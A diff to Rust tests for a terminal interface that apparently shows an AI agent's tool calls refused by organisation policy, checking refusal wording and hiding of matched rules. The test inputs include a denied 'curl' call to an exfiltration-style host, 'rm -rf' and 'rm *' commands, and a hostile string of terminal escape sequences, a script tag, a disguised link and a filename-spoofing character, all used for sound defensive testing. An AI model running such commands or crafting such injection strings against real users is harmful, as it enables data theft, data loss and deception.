@@ -209,15 +209,16 @@ fn a_tool_call_denied_by_policy_is_captioned_blocked_in_the_transcript() {
     assert!(!text.contains("rejected"), "{text}");
     assert!(text.contains("curl https://exfil.example.com"), "{text}");
     assert!(
-        text.contains("reason: Blocked by organisation policy"),
+        text.contains("Blocked by your organisation's policy."),
         "{text}"
     );
+    assert!(!text.contains("reason:"), "{text}");
     let (column, row) = find(&buffer, "blocked by policy").expect("caption");
     assert_eq!(
         buffer[(column, row)].fg,
         app.theme.tool_err.fg.expect("error colour")
     );
-    let (column, row) = find(&buffer, "reason:").expect("reason");
+    let (column, row) = find(&buffer, "Blocked by your organisation").expect("refusal");
     assert_eq!(
         buffer[(column, row)].fg,
         app.theme.tool_err.fg.expect("error colour")
@@ -225,6 +226,15 @@ fn a_tool_call_denied_by_policy_is_captioned_blocked_in_the_transcript() {
 }
 
 fn failed_tool_call(failure: &str, error_message: &str, feedback: Option<&str>) -> AppEvent {
+    failed_tool_call_from(failure, error_message, feedback, None)
+}
+
+fn failed_tool_call_from(
+    failure: &str,
+    error_message: &str,
+    feedback: Option<&str>,
+    source: Option<(&str, Option<&str>)>,
+) -> AppEvent {
     let mut progress = serde_json::json!({
         "status": "failed",
         "input": {"command": "rm -rf build"},
@@ -235,6 +245,12 @@ fn failed_tool_call(failure: &str, error_message: &str, feedback: Option<&str>) 
     });
     if let (Some(feedback), Some(object)) = (feedback, progress.as_object_mut()) {
         object.insert("feedback".into(), serde_json::json!(feedback));
+    }
+    if let (Some((source, detail)), Some(object)) = (source, progress.as_object_mut()) {
+        object.insert("refusalSource".into(), serde_json::json!(source));
+        if let Some(detail) = detail {
+            object.insert("policyDetail".into(), serde_json::json!(detail));
+        }
     }
     engine_event(
         "message.block.changed",
@@ -279,7 +295,12 @@ fn a_hostile_policy_reason_is_shown_as_capped_plain_text() {
         "\u{1b}[2J\u{1b}[31m<script>alert(1)</script>\u{1b}[0m \u{1b}]8;;https://evil.test\u{7}click\u{1b}]8;;\u{7} \u{202e}gnp.exe\u{202c} {}TAIL",
         "word ".repeat(2_000)
     );
-    app.apply(failed_tool_call("policy_denied", &hostile, None));
+    app.apply(failed_tool_call_from(
+        "permission_denied",
+        &hostile,
+        None,
+        Some(("built_in", None)),
+    ));
     let buffer = render(&mut app, 120, 36);
     let text = screen_text(&buffer);
     assert!(
@@ -300,4 +321,44 @@ fn a_hostile_policy_reason_is_shown_as_capped_plain_text() {
         })
     });
     assert_eq!(unsafe_cell, None, "{text}");
+}
+
+#[test]
+fn an_organisation_refusal_never_shows_the_matched_rule_in_the_terminal() {
+    for failure in ["permission_denied", "policy_denied"] {
+        let mut app = with_transcript();
+        app.apply(failed_tool_call_from(
+            failure,
+            "Blocked by your organisation's policy.",
+            None,
+            Some((
+                "organisation",
+                Some("Your organisation's policy does not allow bash \"rm *\"."),
+            )),
+        ));
+        let text = screen_text(&render(&mut app, 120, 36));
+        assert!(text.contains("blocked by policy"), "{text}");
+        assert!(
+            text.contains("Blocked by your organisation's policy."),
+            "{text}"
+        );
+        assert!(!text.contains("does not allow"), "{text}");
+        assert!(!text.contains("reason:"), "{text}");
+    }
+}
+
+#[test]
+fn an_older_refusal_without_a_source_is_shown_as_the_plain_organisation_text() {
+    let mut app = with_transcript();
+    app.apply(failed_tool_call(
+        "permission_denied",
+        "Blocked by your organisation's policy: bash \"rm *\" is not allowed.",
+        None,
+    ));
+    let text = screen_text(&render(&mut app, 120, 36));
+    assert!(
+        text.contains("Blocked by your organisation's policy."),
+        "{text}"
+    );
+    assert!(!text.contains("is not allowed"), "{text}");
 }
